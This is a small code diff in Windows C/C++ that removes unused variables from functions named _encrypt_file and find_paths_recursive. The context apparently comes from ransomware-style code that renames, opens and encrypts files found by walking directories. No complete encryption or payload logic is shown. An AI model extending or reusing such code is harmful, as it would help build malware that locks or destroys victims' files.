@@ -241,8 +241,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
             HANDLE hFile = CreateFileW(newName, GENERIC_READ | GENERIC_WRITE, 0, 0, OPEN_EXISTING, FILE_FLAG_SEQUENTIAL_SCAN | FILE_FLAG_OVERLAPPED, 0);
             /* newName stays allocated for the retry path */
 
-            DWORD dwRead;
-            DWORD dwWrite; BOOL writeOk = TRUE;
+            BOOL writeOk = TRUE;
             if (hFile != INVALID_HANDLE_VALUE) {
                 GetFileSizeEx(hFile, &fileSize);
                 if (BYTE* ioBuffer = (BYTE*)_halloc(g_io)) {
@@ -519,7 +518,6 @@ void find_paths_recursive(LPWSTR dirPath)
         }
     }
 
-    DWORD dwO;
     if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
     {
         WIN32_FIND_DATAW fd;
